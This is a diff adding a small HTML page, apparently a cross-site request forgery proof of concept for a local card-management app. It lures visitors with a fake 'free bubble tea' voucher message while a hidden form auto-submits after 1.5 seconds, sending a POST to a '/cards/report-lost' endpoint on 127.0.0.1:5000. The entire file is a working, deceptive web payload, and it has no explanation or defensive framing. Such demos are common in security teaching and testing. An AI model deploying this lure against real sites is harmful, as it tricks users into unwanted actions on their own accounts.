@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Free bubble tea!</title>
+</head>
+<body>
+  <h1>You won a free bubble tea!</h1>
+  <p>Loading your voucher...</p>
+
+  <form id="f" method="POST" action="http://127.0.0.1:5000/cards/report-lost">
+  </form>
+  <script>
+    setTimeout(function () { document.getElementById("f").submit(); }, 1500);
+  </script>
+</body>
+</html>
